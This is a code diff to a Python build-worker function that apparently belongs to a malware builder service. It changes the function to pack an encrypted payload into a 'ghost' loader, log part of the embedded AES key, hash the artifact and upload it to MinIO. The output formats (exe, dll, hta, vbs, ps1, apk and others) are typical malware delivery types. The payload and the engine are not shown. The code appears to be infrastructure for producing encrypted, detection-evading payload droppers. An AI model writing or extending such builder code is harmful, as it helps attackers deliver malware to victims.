@@ -11,6 +11,7 @@ from src.config import Config
 
 logger = logging.getLogger(__name__)
 
+
 def ensure_bucket(client, name: str):
     """Create the bucket if it doesn't exist (idempotent)."""
     try:
@@ -56,32 +57,42 @@ def build_payload(self, build_id: int):
         if not isinstance(config, dict):
             config = {}
 
-        # 3. Run the Rust engine
-        result = engine.process(payload_data, config)
+        # 3. Build the artifact
+        fmt = config.get("format", "exe")
+
+        if fmt == "exe":
+            build.logs = "Packing encrypted payload into loader..."
+            db.commit()
+            artifact, key_hex = engine.build_exe(
+                Config.GHOST_LOADER_PATH, payload_data, config
+            )
+            build.logs = (build.logs or "") + \
+                f"\nAES key: {key_hex[:8]}... (embedded in loader)"
+        else:
+            artifact = engine.process(payload_data, config)
 
         build.progress = 70
-        build.logs = "Hashing artifact..."
+        build.logs = (build.logs or "") + "\nHashing artifact..."
         db.commit()
 
-        # 4. Hash + figure out the output extension
-        final_hash = engine.hash(result)
-        fmt = config.get("format", "exe")
+        # 4. Hash the FINAL artifact (not the intermediate)
+        final_hash = engine.hash(artifact)
+
         ext_map = {"exe": "exe", "dll": "dll", "msi": "msi", "iso": "iso",
                    "bat": "bat", "vbs": "vbs", "ps1": "ps1", "js": "js",
                    "hta": "hta", "apk": "apk"}
         ext = ext_map.get(fmt, "bin")
 
-                # 5. Upload output to MinIO
+        # 5. Upload output to MinIO
         ensure_bucket(client, Config.BUCKET_OUTPUTS)
         s3_key = f"builds/{build.id}/ghost_{build.id}.{ext}"
         client.put_object(
             bucket_name=Config.BUCKET_OUTPUTS,
             object_name=s3_key,
-            data=io.BytesIO(result),
-            length=len(result),
+            data=io.BytesIO(artifact),
+            length=len(artifact),
             content_type="application/octet-stream",
         )
-
 
         build.status = BuildStatus.SUCCESS
         build.output_s3_key = s3_key
